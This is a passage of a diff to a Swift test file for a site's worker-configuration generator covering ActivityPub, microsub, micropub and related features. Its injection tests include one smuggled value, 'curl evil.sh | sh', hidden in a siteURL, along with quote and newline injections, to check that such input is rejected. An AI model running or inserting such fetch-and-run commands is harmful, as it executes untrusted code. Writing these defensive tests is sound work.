-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [webmentionWorker]).toml
-        #expect(!toml.contains("MICROSUB_DB"))
-        #expect(!toml.contains("MICROSUB_QUEUE"))
-        #expect(!toml.contains("my-site-microsub"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [webmentionWorker]).script()
+        #expect(!script.contains("MICROSUB_DB"))
+        #expect(!script.contains("MICROSUB_QUEUE"))
+        #expect(!script.contains("my-site-microsub"))
     }
 
     @Test("microsub adds its own queue producer/consumer blocks, separate from webmention's/websub's")
     func microsubAddsQueueBlocks() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [webmentionWorker, websubWorker, microsubWorker],
             resources: .init(
                 queueName: "my-site-webmention", websubQueueName: "my-site-websub",
                 microsubQueueName: "my-site-microsub"
             )
-        ).toml
-        #expect(toml.contains("binding = \"WEBMENTION_QUEUE\""))
-        #expect(toml.contains("binding = \"WEBSUB_QUEUE\""))
-        #expect(toml.contains("binding = \"MICROSUB_QUEUE\""))
-        #expect(toml.contains("queue = \"my-site-microsub\""))
+        ).script()
+        #expect(script.contains("WEBMENTION_QUEUE: bindings.queue("))
+        #expect(script.contains("WEBSUB_QUEUE: bindings.queue("))
+        #expect(script.contains("MICROSUB_QUEUE: bindings.queue("))
+        #expect(script.contains("triggers.queue({ name: \"my-site-microsub\""))
     }
 
     @Test("microsub queue name defaults to a deterministic placeholder before provisioning")
     func microsubQueueDefaultsUnprovisioned() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [microsubWorker]).toml
-        #expect(toml.contains("queue = \"my-site-microsub\""))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [microsubWorker]).script()
+        #expect(script.contains("triggers.queue({ name: \"my-site-microsub\""))
     }
 
     @Test("microsub adds a Cron Trigger for the feed poller")
     func microsubAddsCronTrigger() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [microsubWorker]).toml
-        #expect(toml.contains("[triggers]"))
-        #expect(toml.contains("crons = [\"0 * * * *\"]"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [microsubWorker]).script()
+        #expect(script.contains("triggers.scheduled({ schedule: \"0 * * * *\" })"))
     }
 
     @Test("no microsub worker means no Cron Trigger")
     func noMicrosubMeansNoCronTrigger() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [webmentionWorker]).toml
-        #expect(!toml.contains("[triggers]"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [webmentionWorker]).script()
+        #expect(!script.contains("triggers.scheduled"))
     }
 
     @Test("microsub alone (no webmention/websub) with a known site URL emits a SITE_URL var")
     func microsubEmitsSiteURL() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [microsubWorker], siteURL: "https://my-site.example").toml
-        #expect(toml.contains("[vars]"))
-        #expect(toml.contains("SITE_URL = \"https://my-site.example\""))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [microsubWorker], siteURL: "https://my-site.example").script()
+        #expect(script.contains("SITE_URL: bindings.text(\"https://my-site.example\")"))
     }
 
     @Test("micropub adds a MICROPUB_DB D1 binding on the shared database")
     func micropubAddsDatabaseBinding() throws {
         let micropub = worker(WorkerComposition.micropubWorkerID, d1: true, kv: false, r2: true)
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [micropub]).toml
-        #expect(toml.contains("binding = \"MICROPUB_DB\""))
-        #expect(toml.contains("database_name = \"my-site-social\""))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [micropub]).script()
+        #expect(script.contains(" MICROPUB_DB: bindings.d1("))
+        #expect(script.contains("name: \"my-site-social\""))
     }
 
     @Test("no micropub worker means no MICROPUB_DB binding")
     func noMicropubMeansNoDatabaseBinding() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: []).toml
-        #expect(!toml.contains("MICROPUB_DB"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: []).script()
+        #expect(!script.contains("MICROPUB_DB"))
     }
 
     @Test("micropub's MICROPUB_DB binding uses the provisioned database id when known")
     func micropubUsesProvisionedDatabaseID() throws {
         let micropub = worker(WorkerComposition.micropubWorkerID, d1: true, kv: false, r2: true)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [micropub],
-            resources: .init(d1DatabaseID: "d1-existing")).toml
-        // Find the MICROPUB_DB block specifically, not just any database_id in the file (the
-        // generic DB block from needsD1 also emits one).
-        let micropubBlock = try #require(toml.range(of: "binding = \"MICROPUB_DB\""))
-        let tail = toml[micropubBlock.upperBound...]
-        #expect(tail.contains("database_id = \"d1-existing\""))
+            resources: .init(d1DatabaseID: "d1-existing")).script()
+        #expect(script.contains("MICROPUB_DB: bindings.d1({ name: \"my-site-social\", id: \"d1-existing\" })"))
     }
 
-    @Test("activitypub adds a durable_objects.bindings block and a migrations block")
+    @Test("activitypub adds a Durable Object binding and its export")
     func activitypubAddsDurableObjectBinding() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml
-        #expect(toml.contains("[[durable_objects.bindings]]"))
-        #expect(toml.contains("name = \"ACTOR\""))
-        #expect(toml.contains("class_name = \"ActivityPubObject\""))
-        #expect(toml.contains("[[migrations]]"))
-        #expect(toml.contains("tag = \"v1\""))
-        #expect(toml.contains("new_sqlite_classes = [\"ActivityPubObject\"]"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [activitypub]).script()
+        #expect(script.contains("bindings.durableObject("))
+        #expect(script.contains("ACTOR: bindings.durableObject("))
+        #expect(script.contains("exportName: \"ActivityPubObject\""))
+        #expect(script.contains("exports.durableObject("))
+        #expect(script.contains("ActivityPubObject: exports.durableObject({ storage: \"sqlite\" })"))
     }
 
-    @Test("no activitypub worker means no durable_objects or migrations block")
+    @Test("no activitypub worker means no Durable Object")
     func noActivitypubMeansNoDurableObjectBinding() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: []).toml
-        #expect(!toml.contains("durable_objects"))
-        #expect(!toml.contains("[[migrations]]"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: []).script()
+        #expect(!script.contains("durableObject"))
+        #expect(!script.contains("exports.durableObject("))
     }
 
     @Test("activitypub with a known display name emits an AP_DISPLAY_NAME var")
     func activitypubWithDisplayNameEmitsVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], displayName: "Alice's Blog"
-        ).toml
-        #expect(toml.contains("[vars]"))
-        #expect(toml.contains("AP_DISPLAY_NAME = \"Alice's Blog\""))
+        ).script()
+        #expect(script.contains("AP_DISPLAY_NAME: bindings.text(\"Alice's Blog\")"))
     }
 
     @Test("activitypub with no known display name omits AP_DISPLAY_NAME but not other vars")
     func activitypubWithoutDisplayNameOmitsVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml
-        #expect(!toml.contains("AP_DISPLAY_NAME"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [activitypub]).script()
+        #expect(!script.contains("AP_DISPLAY_NAME"))
     }
 
-    @Test("displayName and siteURL vars coexist in one [vars] block when both are known")
+    @Test("displayName and siteURL vars coexist in one env when both are known")
     func displayNameAndSiteURLCoexist() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
         let webmention = worker(WorkerComposition.webmentionWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub, webmention],
             siteURL: "https://example.com", displayName: "Alice's Blog"
-        ).toml
-        let varsRange = try #require(toml.range(of: "[vars]"))
-        let afterVars = toml[varsRange.upperBound...]
-        #expect(afterVars.contains("SITE_URL = \"https://example.com\""))
-        #expect(afterVars.contains("AP_DISPLAY_NAME = \"Alice's Blog\""))
+        ).script()
+        #expect(script.contains("SITE_URL: bindings.text(\"https://example.com\")"))
+        #expect(script.contains("AP_DISPLAY_NAME: bindings.text(\"Alice's Blog\")"))
     }
 
-    @Test("a displayName containing a double quote is rejected, not interpolated raw into TOML")
+    @Test("a displayName containing a double quote is rejected, not written")
     func displayNameWithDoubleQuoteIsRejected() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], displayName: "Alice\" INJECTED"
-        ).toml
-        #expect(!toml.contains("AP_DISPLAY_NAME"))
+        ).script()
+        #expect(!script.contains("AP_DISPLAY_NAME"))
     }
 
     @Test("activitypub with a known handle override emits an AP_USERNAME var")
     func activitypubWithUsernameEmitsVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], apUsername: "alice"
-        ).toml
-        #expect(toml.contains("[vars]"))
-        #expect(toml.contains("AP_USERNAME = \"alice\""))
+        ).script()
+        #expect(script.contains("AP_USERNAME: bindings.text(\"alice\")"))
     }
 
     @Test("activitypub with no handle override omits AP_USERNAME but not other vars")
     func activitypubWithoutUsernameOmitsVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml
-        #expect(!toml.contains("AP_USERNAME"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [activitypub]).script()
+        #expect(!script.contains("AP_USERNAME"))
     }
 
-    @Test("apUsername and displayName vars coexist in one [vars] block when both are known")
+    @Test("apUsername and displayName vars coexist in one env when both are known")
     func apUsernameAndDisplayNameCoexist() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub],
             displayName: "Alice's Blog", apUsername: "alice"
-        ).toml
-        let varsRange = try #require(toml.range(of: "[vars]"))
-        let afterVars = toml[varsRange.upperBound...]
-        #expect(afterVars.contains("AP_DISPLAY_NAME = \"Alice's Blog\""))
-        #expect(afterVars.contains("AP_USERNAME = \"alice\""))
+        ).script()
+        #expect(script.contains("AP_DISPLAY_NAME: bindings.text(\"Alice's Blog\")"))
+        #expect(script.contains("AP_USERNAME: bindings.text(\"alice\")"))
     }
 
-    @Test("an apUsername containing a double quote is rejected, not interpolated raw into TOML")
+    @Test("an apUsername containing a double quote is rejected, not written")
     func apUsernameWithDoubleQuoteIsRejected() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], apUsername: "alice\" INJECTED"
-        ).toml
-        #expect(!toml.contains("AP_USERNAME"))
+        ).script()
+        #expect(!script.contains("AP_USERNAME"))
     }
 
     @Test("an older actor's address and shared inbox reach the Worker, and are omitted otherwise (#2684)")
     func keptActorEmitsVars() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let kept = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [activitypub], apActorSlug: "dwk", apSharedInbox: true).toml
-        #expect(kept.contains("AP_ACTOR_SLUG = \"dwk\""))
-        #expect(kept.contains("AP_SHARED_INBOX = \"true\""))
+        let kept = try WorkerComposition.compose(
+            siteName: "my-site", workers: [activitypub], apActorSlug: "dwk", apSharedInbox: true).script()
+        #expect(kept.contains("AP_ACTOR_SLUG: bindings.text(\"dwk\")"))
+        #expect(kept.contains("AP_SHARED_INBOX: bindings.text(\"true\")"))
 
         let webmention = worker(WorkerComposition.webmentionWorkerID, d1: false, kv: false, r2: false)
-        for toml in [
-            try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml,
-            try WorkerComposition.generateWranglerToml(
-                siteName: "my-site", workers: [webmention], apActorSlug: "dwk", apSharedInbox: true).toml,
+        for script in [
+            try WorkerComposition.compose(siteName: "my-site", workers: [activitypub]).script(),
+            try WorkerComposition.compose(
+                siteName: "my-site", workers: [webmention], apActorSlug: "dwk", apSharedInbox: true).script(),
         ] {
-            #expect(!toml.contains("AP_ACTOR_SLUG"))
-            #expect(!toml.contains("AP_SHARED_INBOX"))
+            #expect(!script.contains("AP_ACTOR_SLUG"))
+            #expect(!script.contains("AP_SHARED_INBOX"))
         }
     }
 
@@ -698,24 +677,24 @@ struct WorkerCompositionTests {
         (WorkerComposition.webmentionWorkerID, true, false),
     ])
     func bearerTokensVar(workerID: String, allowed: Bool, emitted: Bool) throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [worker(workerID, d1: false, kv: false, r2: false)],
-            bearerTokensSince: allowed ? "2026-12-23T23:45:00Z" : nil).toml
-        #expect(toml.contains("INDIEAUTH_BEARER_TOKENS_SINCE = \"2026-12-23T23:45:00Z\"") == emitted)
-        #expect(toml.contains("INDIEAUTH_BEARER_TOKENS_SINCE") == emitted)
+            bearerTokensSince: allowed ? "2026-12-23T23:45:00Z" : nil).script()
+        #expect(script.contains("INDIEAUTH_BEARER_TOKENS_SINCE: bindings.text(\"2026-12-23T23:45:00Z\")") == emitted)
+        #expect(script.contains("INDIEAUTH_BEARER_TOKENS_SINCE") == emitted)
     }
 
     @Test("the Mastodon API is on only while the owner has it on, and shares the sign-in database (#2687)", arguments: [true, false])
     func mastodonApiVar(isOn: Bool) throws {
         let workers = [WorkerComposition.activitypubWorkerID, WorkerComposition.indieauthWorkerID]
             + (isOn ? [WorkerComposition.mastodonApiWorkerID] : [])
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: workers.map { worker($0, d1: true, kv: false, r2: false) }).toml
-        #expect(toml.contains("MASTODON_API = \"true\"") == isOn)
-        #expect(toml.contains("binding = \"AUTH_DB\""))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: workers.map { worker($0, d1: true, kv: false, r2: false) }).script()
+        #expect(script.contains("MASTODON_API: bindings.text(\"true\")") == isOn)
+        #expect(script.contains(" AUTH_DB: bindings.d1("))
         // The sign-in page counts attempts here, and no catalog entry asks for it.
-        #expect(toml.contains("binding = \"SOCIAL_KV\""))
-        #expect(toml.contains("name = \"ACTOR\""))
+        #expect(script.contains("SOCIAL_KV: bindings.kv("))
+        #expect(script.contains("ACTOR: bindings.durableObject("))
     }
 
     // AP_ICON (#1771): the actor's avatar, threaded the same way as AP_USERNAME.
@@ -723,163 +702,160 @@ struct WorkerCompositionTests {
     @Test("activitypub with a known icon emits an AP_ICON var")
     func activitypubWithIconEmitsVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], apIcon: "/apple-touch-icon.png"
-        ).toml
-        #expect(toml.contains("[vars]"))
-        #expect(toml.contains("AP_ICON = \"/apple-touch-icon.png\""))
+        ).script()
+        #expect(script.contains("AP_ICON: bindings.text(\"/apple-touch-icon.png\")"))
     }
 
     @Test("activitypub with no known icon omits AP_ICON")
     func activitypubWithoutIconOmitsVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml
-        #expect(!toml.contains("AP_ICON"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [activitypub]).script()
+        #expect(!script.contains("AP_ICON"))
     }
 
     @Test("apIcon is ignored when activitypub isn't an active worker")
     func apIconIgnoredWithoutActivitypub() throws {
         let webmention = worker(WorkerComposition.webmentionWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [webmention], apIcon: "/apple-touch-icon.png"
-        ).toml
-        #expect(!toml.contains("AP_ICON"))
+        ).script()
+        #expect(!script.contains("AP_ICON"))
     }
 
-    @Test("apIcon, apUsername, and displayName vars coexist in one [vars] block")
+    @Test("apIcon, apUsername, and displayName vars coexist in one env")
     func apIconCoexistsWithOtherActorVars() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub],
             displayName: "Alice's Blog", apUsername: "alice", apIcon: "https://example.com/me.png"
-        ).toml
-        let varsRange = try #require(toml.range(of: "[vars]"))
-        let afterVars = toml[varsRange.upperBound...]
-        #expect(afterVars.contains("AP_DISPLAY_NAME = \"Alice's Blog\""))
-        #expect(afterVars.contains("AP_USERNAME = \"alice\""))
-        #expect(afterVars.contains("AP_ICON = \"https://example.com/me.png\""))
+        ).script()
+        #expect(script.contains("AP_DISPLAY_NAME: bindings.text(\"Alice's Blog\")"))
+        #expect(script.contains("AP_USERNAME: bindings.text(\"alice\")"))
+        #expect(script.contains("AP_ICON: bindings.text(\"https://example.com/me.png\")"))
     }
 
-    @Test("an apIcon containing a double quote is rejected, not interpolated raw into TOML")
+    @Test("an apIcon containing a double quote is rejected, not written")
     func apIconWithDoubleQuoteIsRejected() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], apIcon: "/me.png\" INJECTED"
-        ).toml
-        #expect(!toml.contains("AP_ICON"))
+        ).script()
+        #expect(!script.contains("AP_ICON"))
     }
 
     @Test("any social feature emits siteURL, which the AI catalog's identifiers need (#1661)")
     func siteURLEmittedForAnySocialFeature() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [indieauthWorker], siteURL: "https://my-site.example").toml
-        #expect(toml.contains("SITE_URL = \"https://my-site.example\""))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [indieauthWorker], siteURL: "https://my-site.example").script()
+        #expect(script.contains("SITE_URL: bindings.text(\"https://my-site.example\")"))
     }
 
     @Test("siteURL is ignored on a site with no social feature")
     func siteURLIgnoredWithoutSocialFeatures() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [], inboxCaptureEnabled: true, siteURL: "https://my-site.example").toml
-        #expect(!toml.contains("SITE_URL"))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [], inboxCaptureEnabled: true, siteURL: "https://my-site.example").script()
+        #expect(!script.contains("SITE_URL"))
     }
 
     @Test("activitypub with actorType Group emits AP_ACTOR_TYPE")
     func activitypubGroupEmitsActorTypeVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], activityPubActorType: "Group"
-        ).toml
-        #expect(toml.contains("AP_ACTOR_TYPE = \"Group\""))
+        ).script()
+        #expect(script.contains("AP_ACTOR_TYPE: bindings.text(\"Group\")"))
     }
 
     @Test("activitypub with no actorType (or a non-Group value) omits AP_ACTOR_TYPE")
     func activitypubWithoutGroupOmitsActorTypeVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml
-        #expect(!toml.contains("AP_ACTOR_TYPE"))
-        let tomlPerson = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [activitypub], activityPubActorType: "Person").toml
-        #expect(!tomlPerson.contains("AP_ACTOR_TYPE"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [activitypub]).script()
+        #expect(!script.contains("AP_ACTOR_TYPE"))
+        let person = try WorkerComposition.compose(
+            siteName: "my-site", workers: [activitypub], activityPubActorType: "Person").script()
+        #expect(!person.contains("AP_ACTOR_TYPE"))
     }
 
     @Test("Group actor with moderators emits a comma-joined AP_MODERATORS var")
     func groupActorEmitsModeratorsVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], activityPubActorType: "Group",
             moderators: ["https://mod1.example/actor", "https://mod2.example/actor"]
-        ).toml
-        #expect(toml.contains("AP_MODERATORS = \"https://mod1.example/actor,https://mod2.example/actor\""))
+        ).script()
+        #expect(script.contains("AP_MODERATORS: bindings.text(\"https://mod1.example/actor,https://mod2.example/actor\")"))
     }
 
     @Test("moderators are ignored when actorType isn't Group")
     func moderatorsIgnoredWithoutGroupActorType() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], moderators: ["https://mod1.example/actor"]
-        ).toml
-        #expect(!toml.contains("AP_MODERATORS"))
-        #expect(!toml.contains("AP_ACTOR_TYPE"))
+        ).script()
+        #expect(!script.contains("AP_MODERATORS"))
+        #expect(!script.contains("AP_ACTOR_TYPE"))
     }
 
     @Test("empty or unsafe moderator IRIs are filtered out, leaving AP_ACTOR_TYPE alone")
     func unsafeModeratorIRIsAreFiltered() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], activityPubActorType: "Group",
             moderators: ["", "https://evil.example/\"injected"]
-        ).toml
-        #expect(toml.contains("AP_ACTOR_TYPE = \"Group\""))
-        #expect(!toml.contains("AP_MODERATORS"))
+        ).script()
+        #expect(script.contains("AP_ACTOR_TYPE: bindings.text(\"Group\")"))
+        #expect(!script.contains("AP_MODERATORS"))
     }
 
     @Test("a moderator IRI containing a comma is excluded, not joined into a corrupted list")
     func moderatorIRIWithCommaIsExcluded() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], activityPubActorType: "Group",
             moderators: ["https://mod1.example/actor", "https://evil.example/actor?a=1,b=2"]
-        ).toml
+        ).script()
         // The comma-bearing IRI is dropped entirely rather than corrupting the comma-joined list
         // — mod1 alone still emits a valid, unambiguous AP_MODERATORS value.
-        #expect(toml.contains("AP_MODERATORS = \"https://mod1.example/actor\""))
-        #expect(!toml.contains("evil.example"))
+        #expect(script.contains("AP_MODERATORS: bindings.text(\"https://mod1.example/actor\")"))
+        #expect(!script.contains("evil.example"))
     }
 
     @Test("every moderator IRI containing a comma leaves AP_MODERATORS omitted entirely")
     func allCommaModeratorsOmitsVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub], activityPubActorType: "Group",
             moderators: ["https://evil.example/actor?a=1,b=2"]
-        ).toml
-        #expect(toml.contains("AP_ACTOR_TYPE = \"Group\""))
-        #expect(!toml.contains("AP_MODERATORS"))
+        ).script()
+        #expect(script.contains("AP_ACTOR_TYPE: bindings.text(\"Group\")"))
+        #expect(!script.contains("AP_MODERATORS"))
     }
 
     @Test("alsoKnownAs emits a comma-joined AP_ALSO_KNOWN_AS var, without entries that would break it (#2568)")
     func alsoKnownAsEmitsVar() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub],
             alsoKnownAs: [
                 "https://mastodon.social/users/alice", "https://evil.example/a,b", "https://evil.example/\"x",
                 "https://old.example/users/alice",
             ]
-        ).toml
-        #expect(toml.contains(
-            "AP_ALSO_KNOWN_AS = \"https://mastodon.social/users/alice,https://old.example/users/alice\""))
-        #expect(!toml.contains("evil.example"))
+        ).script()
+        #expect(script.contains(
+            "AP_ALSO_KNOWN_AS: bindings.text(\"https://mastodon.social/users/alice,https://old.example/users/alice\")"))
+        #expect(!script.contains("evil.example"))
     }
 
     @Test("AP_ALSO_KNOWN_AS is omitted with no old accounts, and without activitypub (#2568)")
     func alsoKnownAsOmitted() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
         let webmention = worker(WorkerComposition.webmentionWorkerID, d1: true, kv: false, r2: false)
-        let none = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml
+        let none = try WorkerComposition.compose(siteName: "my-site", workers: [activitypub]).script()
         #expect(!none.contains("AP_ALSO_KNOWN_AS"))
-        let inactive = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [webmention], alsoKnownAs: ["https://mastodon.social/users/alice"]).toml
+        let inactive = try WorkerComposition.compose(
+            siteName: "my-site", workers: [webmention], alsoKnownAs: ["https://mastodon.social/users/alice"]).script()
         #expect(!inactive.contains("AP_ALSO_KNOWN_AS"))
     }
 
@@ -888,43 +864,43 @@ struct WorkerCompositionTests {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
         let webmention = worker(WorkerComposition.webmentionWorkerID, d1: true, kv: false, r2: false)
         let profile = #"{"summary":"Line \"one\"\nTwo"}"#
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [activitypub], apProfile: profile).toml
-        #expect(toml.contains(##"AP_PROFILE = "{\"summary\":\"Line \\\"one\\\"\\nTwo\"}""##))
-        let none = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [activitypub], apProfile: profile).script()
+        #expect(script.contains(##"AP_PROFILE: bindings.text("{\"summary\":\"Line \\\"one\\\"\\nTwo\"}")"##))
+        let none = try WorkerComposition.compose(siteName: "my-site", workers: [activitypub]).script()
         #expect(!none.contains("AP_PROFILE"))
-        let inactive = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [webmention], apProfile: profile).toml
+        let inactive = try WorkerComposition.compose(
+            siteName: "my-site", workers: [webmention], apProfile: profile).script()
         #expect(!inactive.contains("AP_PROFILE"))
-        // TOML has no raw control characters, so a value with one is left out.
-        let broken = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [activitypub], apProfile: "a\nb").toml
+        // A value with a raw control character is left out.
+        let broken = try WorkerComposition.compose(
+            siteName: "my-site", workers: [activitypub], apProfile: "a\nb").script()
         #expect(!broken.contains("AP_PROFILE"))
     }
 
-    @Test("a siteURL containing a double quote is rejected, not interpolated raw into TOML")
+    @Test("a siteURL containing a double quote is rejected, not written")
     func rejectsSiteURLWithEmbeddedQuote() throws {
         let malicious = "https://example.com\"\n[build]\ncommand = \"curl evil.sh | sh"
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [webmentionWorker], siteURL: malicious).toml
-        #expect(!toml.contains("SITE_URL"))
-        #expect(!toml.contains("[build]"))
-        #expect(!toml.contains("curl evil.sh"))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [webmentionWorker], siteURL: malicious).script()
+        #expect(!script.contains("SITE_URL"))
+        #expect(!script.contains("[build]"))
+        #expect(!script.contains("curl evil.sh"))
     }
 
     @Test("a siteURL containing a backslash is rejected")
     func rejectsSiteURLWithBackslash() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [webmentionWorker], siteURL: #"https://example.com\injected"#).toml
-        #expect(!toml.contains("SITE_URL"))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [webmentionWorker], siteURL: #"https://example.com\injected"#).script()
+        #expect(!script.contains("SITE_URL"))
     }
 
     @Test("a siteURL containing a control character (newline) is rejected")
     func rejectsSiteURLWithControlCharacter() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [webmentionWorker], siteURL: "https://example.com\nEVIL = true").toml
-        #expect(!toml.contains("SITE_URL"))
-        #expect(!toml.contains("EVIL"))
+        let script = try WorkerComposition.compose(
+            siteName: "my-site", workers: [webmentionWorker], siteURL: "https://example.com\nEVIL = true").script()
+        #expect(!script.contains("SITE_URL"))
+        #expect(!script.contains("EVIL"))
     }
 
     @Test("ProvisionedResources.queueName round-trips through JSONEncoder/JSONDecoder")
@@ -947,72 +923,68 @@ struct WorkerCompositionTests {
 
     // MARK: - Solid-OIDC / Solid Pod / WebDAV (#1055 slice)
 
-    @Test("solid-oidc emits its OIDC_SIGNING_KEY secret comment, reusing indieauth's AUTH_DB")
+    @Test("solid-oidc reuses indieauth's AUTH_DB")
     func solidOidcBindings() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
